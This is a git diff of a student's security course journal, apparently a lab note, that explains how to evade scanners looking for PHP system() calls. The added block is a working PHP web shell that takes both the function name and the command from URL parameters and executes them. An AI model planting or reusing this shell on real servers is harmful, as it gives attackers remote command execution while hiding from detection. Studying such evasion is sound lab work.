@@ -77,3 +77,14 @@ Scanning tools may look for php files with common functions like system() and ex
 ![image](https://github.com/savannahc502/SavC-TechJournal-SEC260/assets/113316987/e81257d0-93f0-43d3-8570-3c90aedd063c)
 * Here, I am collecting the php function of system and the command as values in the URL, and the php script uses the parameters those values are assigned to to actually execute the script. Therefore while the system() function is not in the actual PHP script, the output is the same. 
 * Use `&` to join multiple GET parameters 
+
+```
+<?PHP
+echo("This is Savannah's Sneaky Script "); 
+
+$command1 = $_GET["cmm"];
+$command2 = $_GET["system"]; 
+$command2($command1); 
+
+?>
+```
